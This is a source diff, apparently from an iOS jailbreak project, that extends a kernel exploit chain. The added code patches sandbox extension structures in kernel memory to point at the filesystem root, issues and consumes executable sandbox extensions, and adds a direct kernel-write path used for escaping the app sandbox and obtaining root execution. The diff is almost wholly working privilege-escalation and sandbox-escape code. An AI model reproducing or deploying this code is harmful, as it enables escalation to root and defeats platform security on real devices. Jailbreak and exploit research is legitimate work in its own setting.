@@ -210,6 +210,7 @@ static int DOTerminusSandboxCheck(const char *operation, int filter, const char 
 
 static BOOL gDOTerminusSandboxForkAllowed = NO;
 static BOOL gDOTerminusSandboxExecAllowed = NO;
+static BOOL gDOTerminusAppExecAllowed = NO;
 
 static BOOL DOTerminusDumpSandboxChecks(void)
 {
@@ -228,11 +229,16 @@ static BOOL DOTerminusDumpSandboxChecks(void)
         appPath.UTF8String
     };
     BOOL execAllowed = NO;
+    BOOL appExecAllowed = NO;
     for (size_t i = 0; i < sizeof(paths) / sizeof(paths[0]); i++) {
         if (!paths[i] || !paths[i][0]) continue;
         int starResult = DOTerminusSandboxCheck("process-exec*", SANDBOX_FILTER_PATH, paths[i]);
         int bareResult = DOTerminusSandboxCheck("process-exec", SANDBOX_FILTER_PATH, paths[i]);
         if (starResult == 0 || bareResult == 0) execAllowed = YES;
+        if (appPath.length && strcmp(paths[i], appPath.UTF8String) == 0 &&
+            (starResult == 0 || bareResult == 0)) {
+            appExecAllowed = YES;
+        }
     }
 
     NSString *documentsDirectory = [[[[NSFileManager defaultManager]
@@ -260,6 +266,7 @@ static BOOL DOTerminusDumpSandboxChecks(void)
         DOTerminusLog(@"sandbox-init: sandbox_init symbol not found");
     }
     gDOTerminusSandboxExecAllowed = execAllowed;
+    gDOTerminusAppExecAllowed = appExecAllowed;
     return execAllowed;
 }
 
@@ -392,34 +399,59 @@ static int DOTerminusFrameType(uint64_t va)
     return (int)kread8(frame + koffsetof(sptm_frame, type));
 }
 
-static BOOL DOTerminusWriteRangeAllowed(uint64_t va, size_t length)
+static int DOTerminusWriteMode(uint64_t va, size_t length)
 {
-    if (!va || length == 0) return NO;
+    if (!va || length == 0) return 0;
     uint64_t last = va + length - 1;
     int firstType = DOTerminusFrameType(va);
     int lastType = DOTerminusFrameType(last);
-    if (firstType != 35 || lastType != 35) {
-        DOTerminusLog(@"sbx: refuse write %#llx..%#llx (SPTM type %d/%d)", va, last, firstType, lastType);
-        return NO;
+    if (firstType != lastType) {
+        DOTerminusLog(@"sbx: refuse mixed-frame write %#llx..%#llx (SPTM type %d/%d)", va, last, firstType, lastType);
+        return 0;
     }
-    if (gJBTerminusWriteIsSafe) {
-        if (gJBTerminusWriteIsSafe(va) != 1 || gJBTerminusWriteIsSafe(last) != 1) {
-            DOTerminusLog(@"sbx: refuse write %#llx..%#llx (page-table safety)", va, last);
-            return NO;
+    if (firstType == 35) {
+        if (gJBTerminusWriteIsSafe &&
+            (gJBTerminusWriteIsSafe(va) != 1 || gJBTerminusWriteIsSafe(last) != 1)) {
+            DOTerminusLog(@"sbx: refuse aperture write %#llx..%#llx (page-table safety)", va, last);
+            return 0;
         }
+        return 1;
     }
-    return YES;
+    if (firstType == 11) {
+        if (!gJBTerminusDirectKwrite || !gJBTerminusWriteIsSafeDirect) {
+            DOTerminusLog(@"sbx: refuse direct write %#llx..%#llx (hook unavailable)", va, last);
+            return 0;
+        }
+        int firstSafe = gJBTerminusWriteIsSafeDirect(va);
+        int lastSafe = gJBTerminusWriteIsSafeDirect(last);
+        if (firstSafe != 1 || lastSafe != 1) {
+            DOTerminusLog(@"sbx: refuse direct write %#llx..%#llx (PTE safety %d/%d)", va, last, firstSafe, lastSafe);
+            return 0;
+        }
+        return 2;
+    }
+    DOTerminusLog(@"sbx: refuse write %#llx..%#llx (SPTM type %d/%d)", va, last, firstType, lastType);
+    return 0;
+}
+
+static BOOL DOTerminusWriteRangeAllowed(uint64_t va, size_t length)
+{
+    return DOTerminusWriteMode(va, length) != 0;
 }
 
 static BOOL DOTerminusKWrite64Checked(uint64_t va, uint64_t value)
 {
-    if (!DOTerminusWriteRangeAllowed(va, 8)) return NO;
+    int mode = DOTerminusWriteMode(va, 8);
+    if (!mode) return NO;
+    if (mode == 2) return gJBTerminusDirectKwrite(va, &value, sizeof(value)) == 0;
     return kwrite64(va, value) == 0;
 }
 
 static BOOL DOTerminusKWriteChecked(uint64_t va, const void *bytes, size_t length)
 {
-    if (!DOTerminusWriteRangeAllowed(va, length)) return NO;
+    int mode = DOTerminusWriteMode(va, length);
+    if (!mode) return NO;
+    if (mode == 2) return gJBTerminusDirectKwrite(va, bytes, length) == 0;
     return kwritebuf(va, bytes, length) == 0;
 }
 
@@ -494,9 +526,9 @@ static BOOL DOTerminusPatchExtensionPathToRoot(uint64_t ext, const char *tag)
     uint8_t original[2] = {0};
     if (kreadbuf(data, original, sizeof(original)) != 0) return NO;
     uint8_t root[2] = {'/', 0};
-    if (kwritebuf(data, root, sizeof(root)) != 0) return NO;
-    if (kwrite64(ext + 0x48, 1) != 0) {
-        kwritebuf(data, original, sizeof(original));
+    if (!DOTerminusKWriteChecked(data, root, sizeof(root))) return NO;
+    if (!DOTerminusKWrite64Checked(ext + 0x48, 1)) {
+        DOTerminusKWriteChecked(data, original, sizeof(original));
         return NO;
     }
     if (DOTerminusVerifySandboxEscape(tag)) {
@@ -504,8 +536,8 @@ static BOOL DOTerminusPatchExtensionPathToRoot(uint64_t ext, const char *tag)
             tag, ext, data, dataLen, kread64(ext + 0x08));
         return YES;
     }
-    kwritebuf(data, original, sizeof(original));
-    kwrite64(ext + 0x48, dataLen);
+    DOTerminusKWriteChecked(data, original, sizeof(original));
+    DOTerminusKWrite64Checked(ext + 0x48, dataLen);
     return NO;
 }
 
@@ -685,13 +717,144 @@ static void DOTerminusDumpExtensionBuckets(uint64_t extSet)
             uint64_t ext = kread_ptr(hdr + 0x08);
             uint64_t data = DOTerminusKernelPtr(ext) ? kread_ptr(ext + 0x40) : 0;
             uint64_t dataLen = DOTerminusKernelPtr(ext) ? kread64(ext + 0x48) : 0;
-            DOTerminusLog(@"sbx: bucket[%d] hdr=%#llx class=%s ext=%#llx data=%#llx len=%llu",
-                bucket, hdr, cls[0] ? cls : "(none)", ext, data, dataLen);
+            char dataPath[65] = {0};
+            if (DOTerminusKernelPtr(data) && dataLen > 1 && dataLen < 4096) {
+                DOTerminusReadString(data, dataPath, sizeof(dataPath));
+            }
+            DOTerminusLog(@"sbx: bucket[%d] hdr=%#llx class=%s ext=%#llx data=%#llx len=%llu path=%s",
+                bucket, hdr, cls[0] ? cls : "(none)", ext, data, dataLen,
+                dataPath[0] ? dataPath : "(none)");
             uint64_t next = kread_ptr(hdr);
             if (!DOTerminusKernelPtr(next) || next == hdr) break;
             hdr = next;
         }
     }
+}
+
+static uint64_t DOTerminusGetExtSet(uint64_t *sandboxOut)
+{
+    uint64_t proc = proc_self();
+    if (!proc) return 0;
+    uint64_t procRo = kread_ptr(proc + koffsetof(proc, proc_ro));
+    uint64_t ucred = DOTerminusKernelPtr(procRo) ? kread_ptr(procRo + koffsetof(proc_ro, ucred)) : 0;
+    uint64_t label = DOTerminusKernelPtr(ucred) ? kread_ptr(ucred + koffsetof(ucred, label)) : 0;
+    uint64_t sandbox = 0;
+    if (DOTerminusKernelPtr(label)) {
+        uint64_t slotAddr = 0xfffffff0083c3fe4ULL + gSystemInfo.kernelConstant.slide;
+        uint32_t slot = kread32(slotAddr);
+        if (slot < 8) {
+            sandbox = kread_ptr(label + 8 + (uint64_t)slot * 8);
+        }
+        if (!DOTerminusKernelPtr(sandbox)) sandbox = kread_ptr(label + 0x10);
+    }
+    if (sandboxOut) *sandboxOut = sandbox;
+    return DOTerminusKernelPtr(sandbox) ? kread_ptr(sandbox + 0x10) : 0;
+}
+
+static BOOL DOTerminusProcessExecAllowed(const char *path)
+{
+    if (!path || !path[0]) return NO;
+    if (DOTerminusSandboxCheck("process-exec*", SANDBOX_FILTER_PATH, path) == 0) return YES;
+    return DOTerminusSandboxCheck("process-exec", SANDBOX_FILTER_PATH, path) == 0;
+}
+
+static BOOL DOTerminusIssueExecutableExtension(const char *appPath)
+{
+    typedef char *(*sbx_issue_fn)(const char *, const char *, uint32_t);
+    typedef int64_t (*sbx_consume_fn)(const char *);
+    sbx_issue_fn issue = (sbx_issue_fn)dlsym(RTLD_DEFAULT, "sandbox_extension_issue_file_to_self");
+    if (!issue) issue = (sbx_issue_fn)dlsym(RTLD_DEFAULT, "sandbox_extension_issue_file");
+    sbx_consume_fn consume = (sbx_consume_fn)dlsym(RTLD_DEFAULT, "sandbox_extension_consume");
+    if (!issue || !consume) {
+        DOTerminusLog(@"sbx[exec]: issue/consume unavailable");
+        return NO;
+    }
+    const char *paths[] = { "/", appPath };
+    for (size_t i = 0; i < sizeof(paths) / sizeof(paths[0]); i++) {
+        if (!paths[i] || !paths[i][0]) continue;
+        errno = 0;
+        char *token = issue("com.apple.sandbox.executable", paths[i], 0);
+        int issueErrno = errno;
+        if (!token) {
+            DOTerminusLog(@"sbx[exec]: issue path=%s failed errno=%d (%s)",
+                paths[i], issueErrno, strerror(issueErrno));
+            continue;
+        }
+        errno = 0;
+        int64_t handle = consume(token);
+        int consumeErrno = errno;
+        free(token);
+        DOTerminusLog(@"sbx[exec]: issue path=%s handle=%lld errno=%d (%s)",
+            paths[i], (long long)handle, consumeErrno, strerror(consumeErrno));
+        if (handle >= 0 && DOTerminusProcessExecAllowed(appPath)) {
+            DOTerminusLog(@"sbx[exec]: granted by issued extension path=%s handle=%lld",
+                paths[i], (long long)handle);
+            return YES;
+        }
+    }
+    return NO;
+}
+
+static BOOL DOTerminusTryExecutableExtension(uint64_t extSet, const char *appPath)
+{
+    if (!DOTerminusKernelPtr(extSet) || !appPath) return NO;
+    uint64_t hdr = kread_ptr(extSet + 4 * 8);
+    for (int hguard = 0; DOTerminusKernelPtr(hdr) && hguard < 16; hguard++) {
+        uint64_t classPtr = kread_ptr(hdr + 0x10);
+        char cls[65] = {0};
+        DOTerminusReadString(classPtr, cls, sizeof(cls));
+        if (strcmp(cls, "com.apple.sandbox.executable") == 0) {
+            uint64_t ext = kread_ptr(hdr + 0x08);
+            for (int eguard = 0; DOTerminusKernelPtr(ext) && eguard < 64; eguard++) {
+                uint64_t data = kread_ptr(ext + 0x40);
+                uint64_t dataLen = kread64(ext + 0x48);
+                if (DOTerminusKernelPtr(data) && dataLen >= 2 && dataLen < 4096) {
+                    char originalPath[65] = {0};
+                    DOTerminusReadString(data, originalPath, sizeof(originalPath));
+                    uint8_t original[2] = {0};
+                    if (kreadbuf(data, original, sizeof(original)) == 0 &&
+                        DOTerminusWriteRangeAllowed(data, 2) &&
+                        DOTerminusWriteRangeAllowed(ext + 0x48, 8)) {
+                        uint8_t root[2] = {'/', 0};
+                        if (DOTerminusKWriteChecked(data, root, sizeof(root)) &&
+                            DOTerminusKWrite64Checked(ext + 0x48, 1)) {
+                            BOOL allowed = DOTerminusProcessExecAllowed(appPath);
+                            DOTerminusLog(@"sbx[exec]: exec ext=%#llx path='%s' -> '/' exec=%d",
+                                ext, originalPath, allowed);
+                            if (allowed) return YES;
+                            DOTerminusKWriteChecked(data, original, sizeof(original));
+                            DOTerminusKWrite64Checked(ext + 0x48, dataLen);
+                        }
+                    }
+                }
+                uint64_t next = kread_ptr(ext);
+                if (!DOTerminusKernelPtr(next) || next == ext) break;
+                ext = next;
+            }
+        }
+        uint64_t nextHdr = kread_ptr(hdr);
+        if (!DOTerminusKernelPtr(nextHdr) || nextHdr == hdr) break;
+        hdr = nextHdr;
+    }
+    return NO;
+}
+
+static BOOL DOTerminusExecEscape(const char *appPath)
+{
+    if (!appPath || !appPath[0]) return NO;
+    if (DOTerminusProcessExecAllowed(appPath)) {
+        DOTerminusLog(@"sbx[exec]: already allowed");
+        return YES;
+    }
+    if (DOTerminusIssueExecutableExtension(appPath)) return YES;
+    uint64_t extSet = DOTerminusGetExtSet(NULL);
+    if (!DOTerminusKernelPtr(extSet)) {
+        DOTerminusLog(@"sbx[exec]: extSet invalid");
+        return NO;
+    }
+    if (DOTerminusTryExecutableExtension(extSet, appPath)) return YES;
+    DOTerminusLog(@"sbx[exec]: executable extension probe failed");
+    return NO;
 }
 
 static int DOTerminusSandboxEscape(void)
@@ -804,11 +967,11 @@ static void DOTerminusProbeTrustCache(void)
         if (kr == 0 && DOTerminusKernelPtr(mem)) {
             uint64_t magic = 0x1122334455667788ULL;
             int ft = DOTerminusFrameType(mem);
-            BOOL safe = DOTerminusWriteRangeAllowed(mem, 8);
-            int wr = safe ? kwrite64(mem, magic) : -1;
+            int mode = DOTerminusWriteMode(mem, 8);
+            int wr = DOTerminusKWrite64Checked(mem, magic) ? 0 : -1;
             uint64_t back = DOTerminusKernelPtr(mem) ? kread64(mem) : 0;
-            DOTerminusLog(@"trustcache: kalloc mem=%#llx ft=%d safe=%d wr=%d back=%#llx match=%d",
-                mem, ft, safe, wr, back, back == magic);
+            DOTerminusLog(@"trustcache: kalloc mem=%#llx ft=%d mode=%d wr=%d back=%#llx match=%d",
+                mem, ft, mode, wr, back, back == magic);
         }
         else {
             DOTerminusLog(@"trustcache: kalloc failed kr=%d", kr);
@@ -1457,11 +1620,14 @@ void *boomerang_server(struct boomerang_info *info)
 
     BOOL terminusForkAllowed = NO;
     BOOL terminusExecAllowed = NO;
+    BOOL terminusAppExecAllowed = NO;
     BOOL terminusSBXEscaped = NO;
+    BOOL terminusExecEscaped = NO;
     if ([self usingTerminusExploit]) {
         DOTerminusDumpEntitlements();
         DOTerminusDumpKernelSandboxState();
         terminusExecAllowed = DOTerminusDumpSandboxChecks();
+        terminusAppExecAllowed = gDOTerminusAppExecAllowed;
         terminusForkAllowed = gDOTerminusSandboxForkAllowed;
         DOTerminusDumpSPTMFrames();
         if (geteuid() != 0) {
@@ -1471,31 +1637,60 @@ void *boomerang_server(struct boomerang_info *info)
             if (sbxResult == 0) {
                 terminusSBXEscaped = YES;
                 DOTerminusLogSBXReadTest();
-                DOTerminusDumpKernelSandboxState();
-                terminusExecAllowed = DOTerminusDumpSandboxChecks();
-                terminusForkAllowed = gDOTerminusSandboxForkAllowed;
-                DOTerminusLog([NSString stringWithFormat:
-                    @"stage: post-sbx fork=%d exec=%d",
-                    terminusForkAllowed, terminusExecAllowed]);
             }
+            terminusExecEscaped = DOTerminusExecEscape([NSBundle mainBundle].executablePath.fileSystemRepresentation);
+            DOTerminusLog(@"stage: exec escape result=%d", terminusExecEscaped);
+            DOTerminusDumpKernelSandboxState();
+            terminusExecAllowed = DOTerminusDumpSandboxChecks();
+            terminusAppExecAllowed = gDOTerminusAppExecAllowed;
+            terminusForkAllowed = gDOTerminusSandboxForkAllowed;
+            DOTerminusLog([NSString stringWithFormat:
+                @"stage: post-sbx sbx=%d exec_escape=%d fork=%d exec=%d app_exec=%d",
+                terminusSBXEscaped, terminusExecEscaped, terminusForkAllowed,
+                terminusExecAllowed, terminusAppExecAllowed]);
         }
     }
 
     if ([self usingTerminusExploit] && geteuid() != 0) {
         DOTerminusLog([NSString stringWithFormat:
-            @"stage: sandbox probe sbx=%d fork=%d exec=%d",
-            terminusSBXEscaped, terminusForkAllowed, terminusExecAllowed]);
-        if (!terminusForkAllowed && !terminusExecAllowed) {
+            @"stage: sandbox probe sbx=%d exec_escape=%d fork=%d exec=%d app_exec=%d",
+            terminusSBXEscaped, terminusExecEscaped, terminusForkAllowed,
+            terminusExecAllowed, terminusAppExecAllowed]);
+        if (!terminusAppExecAllowed) {
             *errOut = [NSError errorWithDomain:JBErrorDomain code:JBErrorCodeFailedGetRoot
                 userInfo:@{NSLocalizedDescriptionKey:
-                    [NSString stringWithFormat:@"Terminus sandbox probe: sbx=%d fork=%d exec=%d; log written",
-                        terminusSBXEscaped, terminusForkAllowed, terminusExecAllowed]}];
+                    [NSString stringWithFormat:@"Terminus sandbox probe: sbx=%d exec_escape=%d fork=%d exec=%d app_exec=%d; log written",
+                        terminusSBXEscaped, terminusExecEscaped, terminusForkAllowed,
+                        terminusExecAllowed, terminusAppExecAllowed]}];
             return;
         }
 
         DOTerminusLog(@"stage: SPTM-safe root exec (sandbox permits process transition)");
-        if (!terminusForkAllowed && terminusExecAllowed && gJBTerminusSetExecSpawn) {
-            NSString *appPath = [NSBundle mainBundle].executablePath;
+        NSString *appPath = [NSBundle mainBundle].executablePath;
+        if (terminusForkAllowed) {
+            int rootExecResult = -1;
+            if (gJBTerminusRootExec) {
+                rootExecResult = gJBTerminusRootExec(appPath.fileSystemRepresentation);
+            }
+            if (rootExecResult != 0) {
+                NSString *message;
+                if (rootExecResult == 1) {
+                    message = @"Terminus milestone reached (root/bootstrap/trustcache; see log)";
+                }
+                else if (rootExecResult == 2) {
+                    message = @"Terminus jailbreak flow completed; userspace reboot in progress";
+                }
+                else if (rootExecResult == -2) {
+                    message = @"Terminus root obtained; child flow did not complete (see log)";
+                }
+                else {
+                    message = [NSString stringWithFormat:@"Terminus root exec failed (%d)", rootExecResult];
+                }
+                *errOut = [NSError errorWithDomain:JBErrorDomain code:JBErrorCodeFailedGetRoot userInfo:@{NSLocalizedDescriptionKey: message}];
+                return;
+            }
+        }
+        else if (gJBTerminusSetExecSpawn) {
             NSString *docsPath = [[[[NSFileManager defaultManager] URLsForDirectory:NSDocumentDirectory inDomains:NSUserDomainMask] firstObject] path] ?: @"";
             NSString *docsEnv = [NSString stringWithFormat:@"TERMINUS_ROOT_DOCS=%@", docsPath];
             char *setexecArgv[] = { (char *)appPath.fileSystemRepresentation, NULL };
@@ -1515,26 +1710,9 @@ void *boomerang_server(struct boomerang_info *info)
                     [NSString stringWithFormat:@"Terminus setexec root transition failed (%d)", setexecResult]}];
             return;
         }
-
-        int rootExecResult = -1;
-        if (gJBTerminusRootExec) {
-            rootExecResult = gJBTerminusRootExec([NSBundle mainBundle].executablePath.fileSystemRepresentation);
-        }
-        if (rootExecResult != 0) {
-            NSString *message;
-            if (rootExecResult == 1) {
-                message = @"Terminus milestone reached (root/bootstrap/trustcache; see log)";
-            }
-            else if (rootExecResult == 2) {
-                message = @"Terminus jailbreak flow completed; userspace reboot in progress";
-            }
-            else if (rootExecResult == -2) {
-                message = @"Terminus root obtained; child flow did not complete (see log)";
-            }
-            else {
-                message = [NSString stringWithFormat:@"Terminus root exec failed (%d)", rootExecResult];
-            }
-            *errOut = [NSError errorWithDomain:JBErrorDomain code:JBErrorCodeFailedGetRoot userInfo:@{NSLocalizedDescriptionKey: message}];
+        else {
+            *errOut = [NSError errorWithDomain:JBErrorDomain code:JBErrorCodeFailedGetRoot
+                userInfo:@{NSLocalizedDescriptionKey:@"Terminus has exec permission but no root transition hook"}];
             return;
         }
     }
